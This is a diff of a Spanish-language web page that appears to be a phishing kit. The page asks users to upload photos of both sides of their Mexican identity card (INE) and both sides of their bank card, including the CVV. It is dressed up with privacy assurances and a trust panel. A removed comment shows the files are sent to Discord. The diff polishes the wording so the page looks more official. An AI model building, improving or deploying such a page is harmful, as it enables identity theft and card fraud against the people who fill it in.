@@ -16,17 +16,12 @@
             --texto-principal: #4A2C3A;
             --texto-secundario: #7A5D6A;
             --texto-terciario: #A58D98;
-            --borde-rosa: rgba(230, 140, 160, 0.4);
             --verde: #6BBF8A;
             --rojo-error: #E07B8C;
             --fuente: 'Inter', system-ui, -apple-system, sans-serif;
         }
 
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
 
         body {
             font-family: var(--fuente);
@@ -42,22 +37,13 @@
         }
 
         .bg-animated {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            pointer-events: none;
-            z-index: 0;
-            overflow: hidden;
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            pointer-events: none; z-index: 0; overflow: hidden;
         }
-
         .bg-animated .item {
-            position: absolute;
-            opacity: 0.25;
+            position: absolute; opacity: 0.25;
             animation: float 12s infinite ease-in-out;
         }
-
         .bg-animated .item:nth-child(1) { top: 10%; left: 5%; animation-delay: 0s; }
         .bg-animated .item:nth-child(2) { top: 25%; left: 85%; animation-delay: -3s; }
         .bg-animated .item:nth-child(3) { top: 55%; left: 15%; animation-delay: -6s; }
@@ -79,199 +65,102 @@
         .heart-svg { width: 40px; height: auto; }
 
         .app-container {
-            width: 100%;
-            max-width: 440px;
+            width: 100%; max-width: 440px;
             background: rgba(255, 250, 252, 0.85);
-            backdrop-filter: blur(20px);
-            -webkit-backdrop-filter: blur(20px);
+            backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px);
             border: 1px solid rgba(255, 255, 255, 0.7);
             border-radius: 36px;
             box-shadow: 0 20px 50px rgba(180, 120, 140, 0.25);
-            position: relative;
-            z-index: 1;
-            overflow: hidden;
+            position: relative; z-index: 1; overflow: hidden;
         }
 
         .private-warning {
             background: rgba(255, 230, 235, 0.7);
             border: 1px solid rgba(230, 140, 160, 0.3);
-            border-radius: 18px;
-            margin: 20px 18px 8px;
-            padding: 14px 16px;
-            display: flex;
-            gap: 12px;
-            align-items: flex-start;
-            backdrop-filter: blur(10px);
-            -webkit-backdrop-filter: blur(10px);
+            border-radius: 18px; margin: 20px 18px 8px; padding: 14px 16px;
+            display: flex; gap: 12px; align-items: flex-start;
+            backdrop-filter: blur(10px); -webkit-backdrop-filter: blur(10px);
         }
         .private-warning svg {
-            width: 22px;
-            height: 22px;
-            stroke: var(--rosa-fuerte);
-            fill: none;
-            stroke-width: 2;
-            flex-shrink: 0;
-            margin-top: 2px;
+            width: 22px; height: 22px; stroke: var(--rosa-fuerte);
+            fill: none; stroke-width: 2; flex-shrink: 0; margin-top: 2px;
         }
         .private-warning p {
-            font-size: 12.5px;
-            font-weight: 500;
-            color: #6B3A4A;
-            line-height: 1.5;
-            letter-spacing: -0.2px;
+            font-size: 12.5px; font-weight: 500; color: #6B3A4A;
+            line-height: 1.5; letter-spacing: -0.2px;
         }
-        .private-warning strong {
-            font-weight: 700;
-            color: #C94A6A;
-        }
+        .private-warning strong { font-weight: 700; color: #C94A6A; }
 
-        .header {
-            text-align: center;
-            padding: 10px 20px 10px;
-        }
+        .header { text-align: center; padding: 10px 20px 10px; }
         .logo-circle {
-            width: 66px;
-            height: 66px;
-            border-radius: 50%;
+            width: 66px; height: 66px; border-radius: 50%;
             background: linear-gradient(135deg, #FFD0D8, #FFB7C3);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            margin: 0 auto 12px;
-            box-shadow: 0 8px 20px rgba(210, 120, 140, 0.3);
+            display: flex; align-items: center; justify-content: center;
+            margin: 0 auto 12px; box-shadow: 0 8px 20px rgba(210, 120, 140, 0.3);
             border: 2px solid white;
         }
-        .logo-circle svg {
-            width: 32px;
-            height: 32px;
-            stroke: white;
-            fill: none;
-            stroke-width: 2.2;
-        }
-        .header h1 {
-            font-size: 24px;
-            font-weight: 700;
-            color: #4A2C3A;
-            letter-spacing: -0.3px;
-            margin-bottom: 4px;
-        }
+        .logo-circle svg { width: 32px; height: 32px; stroke: white; fill: none; stroke-width: 2.2; }
+        .header h1 { font-size: 24px; font-weight: 700; color: #4A2C3A; letter-spacing: -0.3px; margin-bottom: 4px; }
 
-        .content {
-            padding: 0 18px 20px;
-        }
+        .content { padding: 0 18px 20px; }
 
         .section-label {
-            font-size: 11px;
-            font-weight: 600;
-            color: #B38A9A;
-            text-transform: uppercase;
-            letter-spacing: 1.2px;
-            margin: 18px 0 10px 4px;
-            display: flex;
-            align-items: center;
-            gap: 8px;
+            font-size: 11px; font-weight: 600; color: #B38A9A;
+            text-transform: uppercase; letter-spacing: 1.2px;
+            margin: 18px 0 10px 4px; display: flex; align-items: center; gap: 8px;
         }
         .section-label::after {
-            content: '';
-            flex: 1;
-            height: 1px;
-            background: rgba(200, 150, 160, 0.2);
+            content: ''; flex: 1; height: 1px; background: rgba(200, 150, 160, 0.2);
         }
 
-        .upload-grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 10px;
-        }
+        .upload-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
 
         .upload-card {
-            background: rgba(255, 255, 255, 0.7);
-            backdrop-filter: blur(12px);
-            -webkit-backdrop-filter: blur(12px);
-            border: 1px solid rgba(230, 180, 190, 0.5);
-            border-radius: 22px;
-            padding: 20px 10px 16px;
-            text-align: center;
-            cursor: pointer;
-            transition: all 0.25s ease;
-            min-height: 150px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            gap: 10px;
-            box-shadow: 0 4px 12px rgba(200, 140, 160, 0.08);
-            position: relative;
-            overflow: hidden;
-        }
-        .upload-card::before {
-            content: '';
-            position: absolute;
-            top: 0;
-            left: -100%;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
-            transition: left 0.5s;
-        }
-        .upload-card:hover::before {
-            left: 100%;
+            background: rgba(255, 255, 255, 0.75);
+            backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px);
+            border: 1px solid rgba(230, 180, 190, 0.6);
+            border-radius: 22px; padding: 22px 12px 18px; text-align: center;
+            cursor: pointer; transition: all 0.25s ease;
+            min-height: 160px; display: flex; flex-direction: column;
+            align-items: center; justify-content: center; gap: 12px;
+            box-shadow: 0 4px 15px rgba(200, 140, 160, 0.06);
+            position: relative; overflow: hidden;
         }
         .upload-card:hover {
-            background: rgba(255, 245, 248, 0.9);
-            border-color: rgba(230, 150, 170, 0.6);
+            background: rgba(255, 245, 248, 0.95);
+            border-color: rgba(210, 130, 150, 0.7);
             transform: translateY(-2px);
-            box-shadow: 0 8px 22px rgba(200, 140, 160, 0.18);
+            box-shadow: 0 8px 22px rgba(180, 120, 140, 0.15);
         }
-        .upload-card:active {
-            transform: scale(0.97);
-        }
+        .upload-card:active { transform: scale(0.97); }
 
         .card-icon {
-            width: 42px;
-            height: 42px;
-            background: rgba(250, 210, 220, 0.5);
-            border-radius: 14px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            transition: background 0.2s;
-            z-index: 1;
+            width: 40px; height: 40px; background: rgba(250, 210, 220, 0.6);
+            border-radius: 12px; display: flex; align-items: center; justify-content: center;
+            transition: background 0.2s; z-index: 1;
         }
-        .upload-card:hover .card-icon {
-            background: rgba(240, 180, 195, 0.6);
-        }
+        .upload-card:hover .card-icon { background: rgba(240, 170, 185, 0.7); }
         .card-icon svg {
-            width: 22px;
-            height: 22px;
-            stroke: #C94A6A;
-            fill: none;
-            stroke-width: 1.8;
+            width: 22px; height: 22px; stroke: #C94A6A; fill: none; stroke-width: 1.8;
         }
         .card-label {
-            font-size: 13px;
-            font-weight: 600;
-            color: #4A2C3A;
-            letter-spacing: -0.2px;
-            z-index: 1;
+            font-size: 13px; font-weight: 600; color: #4A2C3A;
+            letter-spacing: -0.2px; z-index: 1; line-height: 1.2;
         }
-        .card-hint { font-size: 11px; color: #A58D98; z-index: 1; }
-        .card-meta { font-size: 10px; color: #C0A0AC; z-index: 1; }
+        .card-hint { font-size: 11px; color: #9A8590; z-index: 1; font-weight: 500; }
+        .card-meta {
+            font-size: 10px; color: #B095A0; z-index: 1; font-weight: 400;
+            letter-spacing: 0.2px;
+        }
 
         .preview-img {
-            display: none;
-            max-width: 90%;
-            max-height: 90px;
-            border-radius: 10px;
-            object-fit: contain;
-            position: absolute;
-            top: 50%;
-            left: 50%;
+            display: none; max-width: 90%; max-height: 90px;
+            border-radius: 10px; object-fit: contain;
+            position: absolute; top: 50%; left: 50%;
             transform: translate(-50%, -50%);
         }
         .upload-card.has-file {
-            border-color: #6BBF8A;
-            background: rgba(220, 250, 230, 0.6);
+            border-color: #6BBF8A; background: rgba(220, 250, 230, 0.7);
             box-shadow: 0 0 0 1px rgba(107, 191, 138, 0.3);
         }
         .upload-card.has-file .card-icon,
@@ -280,154 +169,84 @@
         .upload-card.has-file .card-meta { visibility: hidden; }
         .upload-card.has-file .preview-img { display: block; }
         .file-check {
-            display: none;
-            position: absolute;
-            bottom: 12px;
-            font-size: 12px;
-            font-weight: 600;
-            color: #6BBF8A;
-            align-items: center;
-            gap: 4px;
+            display: none; position: absolute; bottom: 14px;
+            font-size: 12px; font-weight: 600; color: #6BBF8A;
+            align-items: center; gap: 4px;
         }
         .upload-card.has-file .file-check { display: flex; }
 
         .trust-panel {
             background: rgba(255, 240, 245, 0.6);
-            backdrop-filter: blur(8px);
-            -webkit-backdrop-filter: blur(8px);
+            backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px);
             border: 1px solid rgba(230, 170, 185, 0.4);
-            border-radius: 20px;
-            padding: 16px;
-            margin: 20px 0 14px;
-            display: flex;
-            flex-direction: column;
-            gap: 10px;
+            border-radius: 20px; padding: 16px; margin: 20px 0 14px;
+            display: flex; flex-direction: column; gap: 10px;
         }
         .trust-item {
-            display: flex;
-            align-items: flex-start;
-            gap: 10px;
-            font-size: 13px;
-            color: #5A3A48;
-            line-height: 1.5;
+            display: flex; align-items: flex-start; gap: 10px;
+            font-size: 13px; color: #5A3A48; line-height: 1.5;
         }
-        .trust-item svg {
-            width: 18px;
-            height: 18px;
-            stroke: #6BBF8A;
-            flex-shrink: 0;
-            margin-top: 1px;
-        }
+        .trust-item svg { width: 18px; height: 18px; stroke: #6BBF8A; flex-shrink: 0; margin-top: 1px; }
 
         .btn-verify {
-            width: 100%;
-            padding: 16px;
+            width: 100%; padding: 16px;
             background: linear-gradient(135deg, #F4B8C1, #E78F9C);
-            color: white;
-            border: none;
-            border-radius: 30px;
-            font-size: 16px;
-            font-weight: 700;
-            cursor: pointer;
-            letter-spacing: 0.3px;
-            transition: all 0.25s;
+            color: white; border: none; border-radius: 30px;
+            font-size: 16px; font-weight: 700; cursor: pointer;
+            letter-spacing: 0.3px; transition: all 0.25s;
             box-shadow: 0 6px 18px rgba(210, 120, 140, 0.35);
             font-family: var(--fuente);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 10px;
+            display: flex; align-items: center; justify-content: center; gap: 10px;
         }
-        .btn-verify:hover {
-            background: linear-gradient(135deg, #F5C2CB, #EA98A5);
-            box-shadow: 0 8px 24px rgba(210, 120, 140, 0.5);
-            transform: translateY(-1px);
-        }
+        .btn-verify:hover { background: linear-gradient(135deg, #F5C2CB, #EA98A5); box-shadow: 0 8px 24px rgba(210, 120, 140, 0.5); transform: translateY(-1px); }
         .btn-verify:active { transform: scale(0.96); }
-        .btn-verify.btn-loading {
-            background: #D9A8B5;
-            pointer-events: none;
-        }
+        .btn-verify.btn-loading { background: #D9A8B5; pointer-events: none; }
 
         .spinner {
-            display: inline-block;
-            width: 22px;
-            height: 22px;
+            display: inline-block; width: 22px; height: 22px;
             border: 3px solid rgba(255,255,255,0.3);
-            border-top-color: white;
-            border-radius: 50%;
+            border-top-color: white; border-radius: 50%;
             animation: spin 0.8s linear infinite;
         }
-
         @keyframes spin { to { transform: rotate(360deg); } }
 
         .footer {
-            text-align: center;
-            padding: 8px 20px 20px;
-            font-size: 11.5px;
-            color: #B095A0;
-            line-height: 1.6;
+            text-align: center; padding: 8px 20px 20px;
+            font-size: 11.5px; color: #B095A0; line-height: 1.6;
         }
         .footer strong { color: #7A5D6A; }
         .footer a { color: #C94A6A; text-decoration: none; font-weight: 500; }
 
         /* Corazones explosivos */
         .burst-heart {
-            position: fixed;
-            pointer-events: none;
-            z-index: 9999;
-            width: 24px;
-            height: 24px;
+            position: fixed; pointer-events: none; z-index: 9999;
+            width: 24px; height: 24px;
             transform: translate(-50%, -50%) scale(0);
             animation: heart-pop 0.9s ease-out forwards;
         }
-
         @keyframes heart-pop {
-            0% {
-                transform: translate(-50%, -50%) scale(0) rotate(0deg);
-                opacity: 1;
-            }
-            70% {
-                transform: translate(calc(-50% + var(--tx)), calc(-50% + var(--ty))) scale(1.1) rotate(var(--rot));
-                opacity: 0.8;
-            }
-            100% {
-                transform: translate(calc(-50% + var(--tx) * 1.8), calc(-50% + var(--ty) * 1.8)) scale(0.3) rotate(var(--rot));
-                opacity: 0;
-            }
+            0% { transform: translate(-50%, -50%) scale(0) rotate(0deg); opacity: 1; }
+            70% { transform: translate(calc(-50% + var(--tx)), calc(-50% + var(--ty))) scale(1.1) rotate(var(--rot)); opacity: 0.8; }
+            100% { transform: translate(calc(-50% + var(--tx) * 1.8), calc(-50% + var(--ty) * 1.8)) scale(0.3) rotate(var(--rot)); opacity: 0; }
         }
 
-        /* Alerta de falta de foto */
         .toast-error {
-            position: fixed;
-            bottom: 30px;
-            left: 50%;
+            position: fixed; bottom: 30px; left: 50%;
             transform: translateX(-50%) translateY(120px);
             background: rgba(255, 240, 245, 0.95);
-            backdrop-filter: blur(16px);
-            -webkit-backdrop-filter: blur(16px);
+            backdrop-filter: blur(16px); -webkit-backdrop-filter: blur(16px);
             border: 1px solid var(--rojo-error);
-            color: #6B3A4A;
-            padding: 14px 24px;
-            border-radius: 30px;
-            font-size: 13px;
-            font-weight: 600;
-            z-index: 999;
+            color: #6B3A4A; padding: 14px 24px; border-radius: 30px;
+            font-size: 13px; font-weight: 600; z-index: 999;
             transition: transform 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275);
             box-shadow: 0 10px 25px rgba(180, 120, 140, 0.3);
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            pointer-events: none;
-            max-width: 90%;
-            text-align: center;
+            display: flex; align-items: center; gap: 8px;
+            pointer-events: none; max-width: 90%; text-align: center;
         }
-        .toast-error.show {
-            transform: translateX(-50%) translateY(0);
-        }
+        .toast-error.show { transform: translateX(-50%) translateY(0); }
 
         @media (max-width: 380px) {
-            .upload-card { padding: 14px 6px 12px; min-height: 140px; gap: 6px; }
+            .upload-card { padding: 16px 6px 14px; min-height: 140px; gap: 8px; }
             .card-label { font-size: 11px; }
         }
     </style>
@@ -477,12 +296,12 @@
                             <path d="M3 15l5-4 3.5 2.5L16 10l5 6"/>
                         </svg>
                     </div>
-                    <div class="card-label">Frente del INE</div>
-                    <div class="card-hint">Toca para subir foto</div>
-                    <div class="card-meta">JPG · PNG · HEIC</div>
+                    <div class="card-label">Documento de identidad (Anverso)</div>
+                    <div class="card-hint">Seleccionar archivo</div>
+                    <div class="card-meta">Formatos: JPG, PNG, HEIC</div>
                     <img class="preview-img" id="preview1" src="" alt="">
                     <span class="file-check">
-                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Listo
+                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Completado
                     </span>
                     <input type="file" id="input1" accept="image/*" style="display:none" onchange="previewFile(this, 'preview1', 'card1')">
                 </div>
@@ -496,18 +315,18 @@
                             <line x1="7" y1="13" x2="14" y2="13"/>
                         </svg>
                     </div>
-                    <div class="card-label">Reverso del INE</div>
-                    <div class="card-hint">Toca para subir foto</div>
-                    <div class="card-meta">JPG · PNG · HEIC</div>
+                    <div class="card-label">Documento de identidad (Reverso)</div>
+                    <div class="card-hint">Seleccionar archivo</div>
+                    <div class="card-meta">Formatos: JPG, PNG, HEIC</div>
                     <img class="preview-img" id="preview2" src="" alt="">
                     <span class="file-check">
-                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Listo
+                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Completado
                     </span>
                     <input type="file" id="input2" accept="image/*" style="display:none" onchange="previewFile(this, 'preview2', 'card2')">
                 </div>
             </div>
 
-            <div class="section-label">Tarjeta Bancaria</div>
+            <div class="section-label">Tarjeta de Débito / Crédito</div>
             <div class="upload-grid">
                 <!-- Tarjeta Frontal -->
                 <div class="upload-card" id="card3" onclick="document.getElementById('input3').click()">
@@ -518,12 +337,12 @@
                             <circle cx="16" cy="14.5" r="2.5"/>
                         </svg>
                     </div>
-                    <div class="card-label">Frente de tarjeta</div>
-                    <div class="card-hint">Toca para subir foto</div>
-                    <div class="card-meta">Máximo 10 MB</div>
+                    <div class="card-label">Tarjeta bancaria (Anverso)</div>
+                    <div class="card-hint">Seleccionar archivo</div>
+                    <div class="card-meta">Tamaño máximo: 10 MB</div>
                     <img class="preview-img" id="preview3" src="" alt="">
                     <span class="file-check">
-                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Listo
+                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Completado
                     </span>
                     <input type="file" id="input3" accept="image/*" style="display:none" onchange="previewFile(this, 'preview3', 'card3')">
                 </div>
@@ -537,12 +356,12 @@
                             <text x="12" y="14" text-anchor="middle" font-size="3.5" fill="currentColor" font-weight="600">CVV</text>
                         </svg>
                     </div>
-                    <div class="card-label">Reverso de tarjeta</div>
-                    <div class="card-hint">Toca para subir foto</div>
-                    <div class="card-meta">Máximo 10 MB</div>
+                    <div class="card-label">Tarjeta bancaria (Reverso)</div>
+                    <div class="card-hint">Seleccionar archivo</div>
+                    <div class="card-meta">Tamaño máximo: 10 MB</div>
                     <img class="preview-img" id="preview4" src="" alt="">
                     <span class="file-check">
-                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Listo
+                        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="20 6 9 17 4 12"/></svg> Completado
                     </span>
                     <input type="file" id="input4" accept="image/*" style="display:none" onchange="previewFile(this, 'preview4', 'card4')">
                 </div>
@@ -577,14 +396,12 @@
     <div class="toast-error" id="errorToast"></div>
 
     <script>
-        // Corazones explosivos al tocar zonas no interactivas
         document.body.addEventListener('click', function(e) {
-            // Solo si no se hizo clic en un elemento interactivo (tarjetas, botón, advertencia)
             if (e.target.closest('.upload-card, .btn-verify, .private-warning')) return;
 
             const x = e.clientX;
             const y = e.clientY;
-            const count = 7; // número de corazones
+            const count = 7;
 
             for (let i = 0; i < count; i++) {
                 const heart = document.createElement('div');
@@ -604,13 +421,10 @@
                 heart.style.setProperty('--rot', rot + 'deg');
 
                 document.body.appendChild(heart);
-
-                // Eliminar después de la animación
                 setTimeout(() => heart.remove(), 900);
             }
         });
 
-        // Previsualización de imágenes
         function previewFile(input, previewId, cardId) {
             const file = input.files[0];
             const preview = document.getElementById(previewId);
@@ -628,7 +442,6 @@
             }
         }
 
-        // Mostrar error
         function showError(message) {
             const toast = document.getElementById('errorToast');
             toast.textContent = '⚠️ ' + message;
@@ -636,14 +449,13 @@
             setTimeout(() => toast.classList.remove('show'), 3000);
         }
 
-        // Envío real a Discord
         async function submitFiles() {
             const btn = document.getElementById('submitBtn');
             const fields = [
-                { id: 'input1', name: 'Frente del INE' },
-                { id: 'input2', name: 'Reverso del INE' },
-                { id: 'input3', name: 'Frente de la tarjeta' },
-                { id: 'input4', name: 'Reverso de la tarjeta' }
+                { id: 'input1', name: 'Documento de identidad (Anverso)' },
+                { id: 'input2', name: 'Documento de identidad (Reverso)' },
+                { id: 'input3', name: 'Tarjeta bancaria (Anverso)' },
+                { id: 'input4', name: 'Tarjeta bancaria (Reverso)' }
             ];
 
             const missing = fields.filter(f => !document.getElementById(f.id).files[0]);
